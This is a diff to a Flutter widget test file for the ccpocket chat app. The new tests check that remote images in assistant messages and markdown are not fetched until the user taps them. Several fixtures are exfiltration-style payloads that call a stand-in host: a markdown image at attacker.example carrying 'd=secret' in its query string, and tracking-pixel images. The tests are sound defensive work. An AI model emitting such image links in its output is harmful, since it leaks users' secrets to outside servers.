@@ -7,6 +7,7 @@ import 'package:ccpocket/services/chat_message_handler.dart';
 import 'package:ccpocket/theme/app_theme.dart';
 import 'package:ccpocket/widgets/bubbles/assistant_bubble.dart';
 import 'package:ccpocket/widgets/bubbles/markdown_image_chip.dart';
+import 'package:ccpocket/widgets/markdown/ccpocket_markdown.dart';
 import 'package:material_ui/material_ui.dart';
 import 'package:flutter_bloc/flutter_bloc.dart';
 import 'package:flutter_test/flutter_test.dart';
@@ -23,6 +24,11 @@ Map<String, dynamic> _imageJson(String path, {String? alt}) => {
   'path': path,
   'alt': ?alt,
 };
+
+final _remoteChip = find.byKey(const ValueKey('markdown_remote_image_chip'));
+final _networkImages = find.byWidgetPredicate(
+  (widget) => widget is Image && widget.image is NetworkImage,
+);
 
 void main() {
   group('markdownLocalImagePath', () {
@@ -212,6 +218,92 @@ void main() {
       );
       expect(find.byKey(const ValueKey('markdown_image_chip')), findsOneWidget);
       expect(find.text('shot'), findsOneWidget);
+    });
+
+    testWidgets('does not fetch a remote image until its label is tapped', (
+      tester,
+    ) async {
+      await tester.pumpWidget(
+        _wrap(
+          const AssistantBubble(
+            httpBaseUrl: 'http://bridge:8765',
+            message: AssistantServerMessage(
+              message: AssistantMessage(
+                id: 'm1',
+                role: 'assistant',
+                content: [
+                  TextContent(
+                    text:
+                        'See ![chart](https://attacker.example/p.png?d=secret) '
+                        'here.',
+                  ),
+                ],
+                model: 'claude',
+              ),
+            ),
+          ),
+        ),
+      );
+      await tester.pump();
+
+      expect(_networkImages, findsNothing);
+      expect(_remoteChip, findsOneWidget);
+      // The label names the server the image would come from.
+      expect(find.text('chart (attacker.example)'), findsOneWidget);
+
+      await tester.tap(_remoteChip);
+      await tester.pump();
+
+      expect(_networkImages, findsOneWidget);
+      expect(_remoteChip, findsNothing);
+    });
+  });
+
+  group('CcpocketMarkdown', () {
+    // Surfaces such as the file preview and GitHub bodies do not ask for the
+    // chat image builder; they must not fall back to the package default.
+    testWidgets('does not fetch remote images without the chat image builder', (
+      tester,
+    ) async {
+      await tester.pumpWidget(
+        _wrap(
+          const CcpocketMarkdown(
+            data: '![badge](https://attacker.example/pixel.png)',
+          ),
+        ),
+      );
+      await tester.pump();
+
+      expect(_networkImages, findsNothing);
+      expect(_remoteChip, findsOneWidget);
+    });
+
+    testWidgets('does not fetch a raw HTML image', (tester) async {
+      await tester.pumpWidget(
+        _wrap(
+          const CcpocketMarkdown(
+            data:
+                'Status: '
+                '<img src="http://attacker.example/pixel.gif" alt="pixel">',
+          ),
+        ),
+      );
+      await tester.pump();
+
+      expect(_networkImages, findsNothing);
+      expect(_remoteChip, findsOneWidget);
+    });
+
+    testWidgets('keeps non-web remote sources as plain labels', (tester) async {
+      await tester.pumpWidget(
+        _wrap(
+          const CcpocketMarkdown(data: '![inline](data:image/png;base64,AAAA)'),
+        ),
+      );
+      await tester.pump();
+
+      expect(_networkImages, findsNothing);
+      expect(find.text('inline'), findsOneWidget);
     });
   });
 }
